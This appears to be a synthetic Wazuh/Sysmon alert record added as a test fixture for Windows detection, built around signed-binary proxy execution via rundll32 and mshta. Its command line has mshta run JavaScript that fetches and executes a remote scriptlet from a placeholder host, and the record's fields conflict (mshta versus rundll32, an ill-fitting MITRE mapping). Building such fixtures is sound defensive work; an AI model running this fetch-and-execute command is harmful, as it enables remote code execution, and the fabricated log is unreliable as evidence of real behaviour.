@@ -1,0 +1,93 @@
+{
+  "agent": {
+    "ip": "192.168.0.101",
+    "name": "win11-lab01",
+    "id": "002"
+  },
+  "manager": {
+    "name": "wazuh.manager"
+  },
+  "data": {
+    "win": {
+      "eventdata": {
+        "originalFileName": "MSHTA.EXE",
+        "image": "C:\\\\Windows\\\\System32\\\\mshta.exe",
+        "product": "Microsoft® Windows® Operating System",
+        "parentProcessGuid": "{7caaa456-0a80-6ab4-9e02-000000001c00}",
+        "description": "Windows host process (Rundll32)",
+        "logonGuid": "{7caaa456-fde3-6ab3-6b68-080000000000}",
+        "parentCommandLine": "\\\"cmd.exe\\\" /c rundll32.exe pcwutl.dll,LaunchApplication %windir%\\\\System32\\\\notepad.exe",
+        "processGuid": "{7caaa456-0a80-6ab4-a002-000000001c00}",
+        "logonId": "0x8686b",
+        "parentProcessId": "20072",
+        "processId": "21912",
+        "currentDirectory": "C:\\\\Users\\\\brokcat\\\\AppData\\\\Local\\\\Temp\\\\",
+        "utcTime": "2026-09-23 17:21:04.182",
+        "hashes": "MD5=0AE8896B13D785C56A75A5DAC3809036,SHA256=F3E73F8A59B991FA8CDB91D4B37E11110C33A9EABDB25AF8AC8AB5CCF9E3BBF5,IMPHASH=C8B70D465C35D895C4171BAF042BB63A",
+        "parentImage": "C:\\\\Windows\\\\System32\\\\cmd.exe",
+        "company": "Microsoft Corporation",
+        "commandLine": "mshta.exe javascript:a=(GetObject('script:https://example.invalid/x.sct')).Exec();close();",
+        "integrityLevel": "High",
+        "fileVersion": "10.0.26100.9278 (WinBuild.160101.0800)",
+        "user": "DESKTOP-C7MR45U\\\\brokcat",
+        "terminalSessionId": "1",
+        "parentUser": "DESKTOP-C7MR45U\\\\brokcat"
+      },
+      "system": {
+        "eventID": "1",
+        "keywords": "0x8000000000000000",
+        "providerGuid": "{5770385f-c22a-43e0-bf4c-06f5698ffbd9}",
+        "level": "4",
+        "channel": "Microsoft-Windows-Sysmon/Operational",
+        "opcode": "0",
+        "message": "\"Process Create:\r\nRuleName: -\r\nUtcTime: 2026-09-23 17:21:04.182\r\nProcessGuid: {7caaa456-0a80-6ab4-a002-000000001c00}\r\nProcessId: 21912\r\nImage: C:\\Windows\\System32\\rundll32.exe\r\nFileVersion: 10.0.26100.9278 (WinBuild.160101.0800)\r\nDescription: Windows host process (Rundll32)\r\nProduct: Microsoft® Windows® Operating System\r\nCompany: Microsoft Corporation\r\nOriginalFileName: RUNDLL32.EXE\r\nCommandLine: rundll32.exe  pcwutl.dll,LaunchApplication C:\\WINDOWS\\System32\\notepad.exe\r\nCurrentDirectory: C:\\Users\\brokcat\\AppData\\Local\\Temp\\\r\nUser: DESKTOP-C7MR45U\\brokcat\r\nLogonGuid: {7caaa456-fde3-6ab3-6b68-080000000000}\r\nLogonId: 0x8686B\r\nTerminalSessionId: 1\r\nIntegrityLevel: High\r\nHashes: MD5=0AE8896B13D785C56A75A5DAC3809036,SHA256=F3E73F8A59B991FA8CDB91D4B37E11110C33A9EABDB25AF8AC8AB5CCF9E3BBF5,IMPHASH=C8B70D465C35D895C4171BAF042BB63A\r\nParentProcessGuid: {7caaa456-0a80-6ab4-9e02-000000001c00}\r\nParentProcessId: 20072\r\nParentImage: C:\\Windows\\System32\\cmd.exe\r\nParentCommandLine: \"cmd.exe\" /c rundll32.exe pcwutl.dll,LaunchApplication %windir%\\System32\\notepad.exe\r\nParentUser: DESKTOP-C7MR45U\\brokcat\"",
+        "version": "5",
+        "systemTime": "2026-09-23T17:21:04.1969574Z",
+        "eventRecordID": "12233",
+        "threadID": "5960",
+        "computer": "DESKTOP-C7MR45U",
+        "task": "1",
+        "processID": "5052",
+        "severityValue": "INFORMATION",
+        "providerName": "Microsoft-Windows-Sysmon"
+      }
+    }
+  },
+  "rule": {
+    "firedtimes": 6,
+    "mail": false,
+    "level": 3,
+    "description": "Suspicious Windows cmd shell execution",
+    "groups": [
+      "sysmon",
+      "sysmon_eid1_detections",
+      "windows"
+    ],
+    "mitre": {
+      "technique": [
+        "Account Discovery",
+        "Windows Command Shell"
+      ],
+      "id": [
+        "T1087",
+        "T1059.003"
+      ],
+      "tactic": [
+        "Discovery",
+        "Execution"
+      ]
+    },
+    "id": "92032"
+  },
+  "decoder": {
+    "name": "windows_eventchannel"
+  },
+  "input": {
+    "type": "log"
+  },
+  "@timestamp": "2026-09-23T17:21:07.232Z",
+  "location": "EventChannel",
+  "id": "1790184067.1470478",
+  "timestamp": "2026-09-23T17:21:07.232+0000",
+  "_note_corpus": "SYNTHETIQUE (derive de 100107-signed-binary-proxy-rundll32.json) : mshta + javascript: (motif du blocage Defender, jamais vu dans Sysmon)"
+}
